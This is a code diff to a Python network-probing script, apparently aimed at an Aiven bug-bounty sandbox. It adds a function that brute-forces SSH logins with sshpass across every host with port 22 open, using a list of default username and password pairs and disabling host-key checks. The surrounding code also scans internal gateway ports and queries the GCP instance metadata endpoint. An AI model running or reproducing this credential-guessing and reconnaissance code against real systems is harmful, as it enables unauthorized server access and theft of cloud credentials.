@@ -187,6 +187,23 @@ def _dns6(name):
         return "NX:" + str(e)[:60]
 
 
+def ssh_try(addr, user, pw, tmo=6):
+    """Password attempt via sshpass+ssh; returns 'OK' if login succeeded."""
+    try:
+        cmd = ["sshpass", "-p", pw, "ssh", "-o", "BatchMode=no",
+               "-o", "StrictHostKeyChecking=no", "-o", "UserKnownHostsFile=/dev/null",
+               "-o", "ConnectTimeout=5", "-o", "PreferredAuthentications=password,keyboard-interactive",
+               "-o", "PubkeyAuthentication=no", "-o", "NumberOfPasswordPrompts=1",
+               "-o", "LogLevel=ERROR", "-p", "22", "%s@%s" % (user, addr), "id; hostname"]
+        r = subprocess.run(cmd, capture_output=True, text=True, timeout=tmo)
+        out = (r.stdout or "") + (r.stderr or "")
+        if r.returncode == 0 and "uid=" in out:
+            return "OK:" + out.strip()[:200]
+        return "FAIL rc=%d %s" % (r.returncode, out.strip()[:120])
+    except Exception as e:
+        return "ERR:" + str(e)[:80]
+
+
 def run_probe():
     try:
         import urllib.request as _u
@@ -232,15 +249,17 @@ def run_probe():
             "gw4_18099": tcp("10.132.0.1", 18099),
             "gw4_9090": tcp("10.132.0.1", 9090),
         },
-        "v8": {
-            "nc_ssh_banners": {a: ssh_banner(a) for a in hs.get("open", {}) if 22 in hs["open"][a]},
-            "tgt_ula_1_1000": scan_range(TGT6, 1, 1000),
-            "tgt_int_long": {"12691": tcp(TGT4_INT, 12691, tmo=5.0),
-                            "12692": tcp(TGT4_INT, 12692, tmo=5.0)},
-            "dns6": {
-                "target.e": _dns6(TGT_PUB),
-                "target.i": _dns6("falcon-bug-bounty-flag-pgsql-dev-sandbox.i.aivencloud.com"),
-            },
+        "v9": {
+            "ssh_attempts": {a: {("%s/%s" % (u, p)): ssh_try(a, u, p)
+                                 for u, p in [("root", "root"), ("root", "password"),
+                                              ("root", "aiven"), ("root", "ctf"),
+                                              ("root", "123456"), ("root", "ssh"),
+                                              ("aiven", "aiven"), ("aiven", "password"),
+                                              ("admin", "admin"), ("admin", "password"),
+                                              ("root", "1234"), ("root", "12345"),
+                                              ("root", "12345678"), ("root", "qwerty"),
+                                              ("root", "letmein"), ("root", "toor")]}
+                              for a in hs.get("open", {}) if 22 in hs["open"][a]},
         },
         "meta": {
             "gcp_instance": http_get("http://169.254.169.254/computeMetadata/v1/instance/?recursive=false",
